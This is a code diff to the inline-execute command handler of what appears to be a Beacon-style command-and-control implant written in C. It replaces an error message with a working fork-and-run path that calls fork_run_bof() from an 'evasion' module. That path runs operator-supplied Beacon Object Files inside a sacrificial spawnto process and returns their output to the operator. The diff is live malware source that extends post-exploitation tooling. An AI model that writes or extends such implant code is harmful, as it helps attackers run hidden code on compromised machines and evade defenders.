@@ -9,11 +9,11 @@
 // argument blob (CS big-endian z/Z/i/s/b — the BOF consumes it through
 // BeaconData*).
 //
-// W-A is inline-only: fork_and_run_int != 0 is rejected loudly (the
-// fork-and-run BOF bootstrap is a later wave). The COFF runs on the
-// tasking thread via src/bof/coff_loader.cc; BeaconOutput/BeaconPrintf
-// output captured in inst->BofOutput is appended to the task response,
-// and any CALLBACK_ERROR (0x0d) flags the response as an error.
+// fork_and_run_int selects the mode: 0 runs the COFF on the tasking thread via
+// src/bof/coff_loader.cc (output captured in inst->BofOutput, CALLBACK_ERROR
+// (0x0d) flags the response as an error); 1 hands the COFF + packed args to
+// fork_run_bof() — the BOF bootstrap PIC stub runs inside a sacrificial
+// spawnto process and the pipe output is returned.
 
 #include "config.h"
 #ifdef INCLUDE_CMD_INLINE_EXECUTE
@@ -21,21 +21,18 @@
 #include "commands.h"
 #include "common.h"
 #include "../bof/bof_loader.h"
+#include "evasion/fork_and_run.h"
 
 VOID cmd_inline_execute(PINSTANCE inst, PPARSER args, PPACKAGE response) {
     // Wire order is the contract: fork_and_run_int -> bof_data -> bof_args.
-    DWORD fork_and_run = parser_int32(args);
+    // v1 semantics: the first int is a fork flag selecting between the inline
+    // COFF run (tasking thread) and the fork-and-run BOF bootstrap (sacrificial
+    // spawnto process via the stamped BOF_BOOTSTRAP PIC stub).
+    DWORD fork_flag = parser_int32(args);
     DWORD bof_len = 0;
     BYTE* bof = parser_bytes(args, &bof_len);
     DWORD packed_len = 0;
     BYTE* packed = parser_bytes(args, &packed_len);
-
-    if (fork_and_run) {
-        package_add_string(inst, response,
-            XSTR("fork_and_run is not implemented yet (P3 W-A is inline-only); task again without Fork & Run"));
-        response->is_error = TRUE;
-        return;
-    }
 
     if (!bof || bof_len == 0) {
         package_add_string(inst, response,
@@ -47,6 +44,30 @@ VOID cmd_inline_execute(PINSTANCE inst, PPARSER args, PPACKAGE response) {
     // no args is legal: go(NULL, 0) — BOFs without args parse nothing
     if (!packed) packed_len = 0;
 
+    // ---- Fork-and-run path: BOF bootstrap stub in a sacrificial process ----
+    if (fork_flag) {
+        DBG(inst, "[ES] cmd_inline_execute [fork-and-run]");
+        BYTE* output = NULL;
+        DWORD output_len = 0;
+
+        if (!fork_run_bof(inst, bof, bof_len, packed, packed_len,
+                          &output, &output_len)) {
+            package_add_string(inst, response,
+                XSTR("fork-and-run failed (no spawnto configured or BOF stub not built)"));
+            response->is_error = TRUE;
+            return;
+        }
+
+        if (output && output_len > 0) {
+            package_add_bytes(inst, response, output, output_len);
+            es_free(inst, output);
+        } else {
+            package_add_string(inst, response, XSTR("(no output)"));
+        }
+        return;
+    }
+
+    // ---- Inline path (original) ----
     bof_capture_reset(inst);
 
     DWORD rc = bof_execute_coff(inst, bof, bof_len, packed, packed_len, response);
